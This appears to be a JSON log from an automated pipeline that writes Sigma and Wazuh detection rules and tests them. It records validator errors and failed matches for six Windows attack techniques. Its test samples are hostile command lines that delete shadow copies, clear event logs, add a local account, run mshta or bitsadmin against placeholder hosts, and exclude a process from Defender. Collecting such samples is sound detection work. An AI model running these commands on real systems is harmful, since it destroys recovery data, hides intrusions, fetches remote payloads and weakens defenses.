@@ -1,0 +1,190 @@
+{
+ "shadow_copy_delete": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "while parsing a block mapping\n  in \"<unicode string>\", line 19, column 9:\n            Image|endswith: '\\vssadmin.exe', ... \n            ^\nexpected <block end>, but found ','\n  in \"<unicode string>\", line 19, column 40:\n     ...  Image|endswith: '\\vssadmin.exe', '\\wmic.exe'\n                                         ^"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "sigma check: InvalidATTACKTagIssue for tag attack.privilege_escalation",
+     "sigma check: InvalidATTACKTagIssue for tag attack.t1094.001",
+     "valid tactic tags are: attack.collection, attack.command-and-control, attack.credential-access, attack.defense-impairment, attack.discovery, attack.execution, attack.exfiltration, attack.impact, attack.initial-access, attack.lateral-movement, attack.persistence, attack.privilege-escalation, attack.reconnaissance, attack.resource-development, attack.stealth. If a sub-technique like attack.t1070.001 is rejected, use its parent technique (attack.t1070).",
+     "real ATT&CK techniques whose names match this rule: attack.t1070.004 (File Deletion); attack.t1485.001 (Lifecycle-Triggered Deletion); attack.t1003.008 (/etc/passwd and /etc/shadow); attack.t1006 (Direct Volume Access); attack.t1564 (Hide Artifacts); attack.t1665 (Hide Infrastructure)"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: wmic shadowcopy delete"
+    ]
+   }
+  ]
+ },
+ "event_log_clear": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "sigma check: InvalidATTACKTagIssue for tag attack.privilege_escalation",
+     "valid tactic tags are: attack.collection, attack.command-and-control, attack.credential-access, attack.defense-impairment, attack.discovery, attack.execution, attack.exfiltration, attack.impact, attack.initial-access, attack.lateral-movement, attack.persistence, attack.privilege-escalation, attack.reconnaissance, attack.resource-development, attack.stealth. If a sub-technique like attack.t1070.001 is rejected, use its parent technique (attack.t1070).",
+     "real ATT&CK techniques whose names match this rule: attack.t1685.005 (Clear Windows Event Logs); attack.t1546.003 (Windows Management Instrumentation Event Subscription); attack.t1685.001 (Disable or Modify Windows Event Log); attack.t1204.001 (Malicious Link); attack.t1204.002 (Malicious File); attack.t1204.003 (Malicious Image); attack.t1204.004 (Malicious Copy and Paste); attack.t1204.005 (Malicious Library)"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "does NOT match this malicious command line: wevtutil cl Security",
+     "does NOT match this malicious command line: wevtutil.exe clear-log System",
+     "wrongly matches this benign command line: wevtutil qe Security /c:5 /f:text"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: wevtutil cl Security",
+     "wrongly matches this benign command line: wevtutil qe Security /c:5 /f:text"
+    ]
+   }
+  ]
+ },
+ "local_user_created": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "sigma check: InvalidATTACKTagIssue for tag attack.privilege_escalation",
+     "sigma check: InvalidATTACKTagIssue for tag attack.account_management",
+     "valid tactic tags are: attack.collection, attack.command-and-control, attack.credential-access, attack.defense-impairment, attack.discovery, attack.execution, attack.exfiltration, attack.impact, attack.initial-access, attack.lateral-movement, attack.persistence, attack.privilege-escalation, attack.reconnaissance, attack.resource-development, attack.stealth. If a sub-technique like attack.t1070.001 is rejected, use its parent technique (attack.t1070).",
+     "real ATT&CK techniques whose names match this rule: attack.t1087.001 (Local Account); attack.t1136.001 (Local Account); attack.t1497.002 (User Activity Based Checks); attack.t1548.002 (Bypass User Account Control); attack.t1003.002 (Security Account Manager); attack.t1027.010 (Command Obfuscation); attack.t1036.010 (Masquerade Account Name); attack.t1059 (Command and Scripting Interpreter)"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "does NOT match this malicious command line: C:\\Windows\\system32\\net1 user helpdesk Winter2026! /add"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "sigma check: DanglingDetectionIssue"
+    ]
+   }
+  ]
+ },
+ "mshta_remote": {
+  "sigma_ok": true,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "sigma check: InvalidATTACKTagIssue for tag attack.t1196",
+     "valid tactic tags are: attack.collection, attack.command-and-control, attack.credential-access, attack.defense-impairment, attack.discovery, attack.execution, attack.exfiltration, attack.impact, attack.initial-access, attack.lateral-movement, attack.persistence, attack.privilege-escalation, attack.reconnaissance, attack.resource-development, attack.stealth. If a sub-technique like attack.t1070.001 is rejected, use its parent technique (attack.t1070).",
+     "real ATT&CK techniques whose names match this rule: attack.t1216 (System Script Proxy Execution); attack.t1055.003 (Thread Execution Hijacking); attack.t1127 (Trusted Developer Utilities Proxy Execution); attack.t1202 (Indirect Command Execution); attack.t1203 (Exploitation for Client Execution); attack.t1204 (User Execution); attack.t1218 (System Binary Proxy Execution); attack.t1480 (Execution Guardrails)"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": []
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 1,
+    "problems": [
+     "the root element must be <rule id=\"100900\" ...>"
+    ]
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 2,
+    "problems": [
+     "the rule could not be run against test events: unsupported field win.eventdata.Image; use one of win.eventdata.newProcessName, win.eventdata.commandLine, win.eventdata.parentProcessName, win.eventdata.subjectUserName"
+    ]
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: mshta.exe http://203.0.113.7/update.hta",
+     "does NOT match this malicious command line: \"C:\\Windows\\SysWOW64\\mshta.exe\" https://example.org/a.hta"
+    ]
+   }
+  ]
+ },
+ "bitsadmin_download": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "does NOT match this malicious command line: bitsadmin.exe /addfile job1 https://example.org/p.dll C:\\Temp\\p.dll"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "does NOT match this malicious command line: bitsadmin.exe /addfile job1 https://example.org/p.dll C:\\Temp\\p.dll"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "sigma check failed:  | Expected {{{'1' | 'any' | 'all'} 'of' W:(*-0-9A-Z_a-z)} |    |\n|       | W:(-0-9A-Z_a-z)}, found end of text  (at char 17), (line:1,  |\n|       | col:18) in C:\\Users\\En\\AppData\\Local\\Temp\\tmps1c3zdgd\\proc_c |\n|       | reation_win_detection_writer_candidate.yml                   |\n+-------+--------------------------------------------------------------+\nNo validation issues found.\nCheck failure\n"
+    ]
+   }
+  ]
+ },
+ "defender_exclusion": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "does NOT match this malicious command line: pwsh -Command \"Add-MpPreference -ExclusionProcess 'a.exe'\""
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "while parsing a block mapping\n  in \"<unicode string>\", line 18, column 9:\n            Image|endswith: '\\powershell.exe ... \n            ^\nexpected <block end>, but found ','\n  in \"<unicode string>\", line 18, column 42:\n     ... mage|endswith: '\\powershell.exe', '\\pwsh.exe'\n                                         ^"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: pwsh -Command \"Add-MpPreference -ExclusionProcess 'a.exe'\""
+    ]
+   }
+  ]
+ }
+}
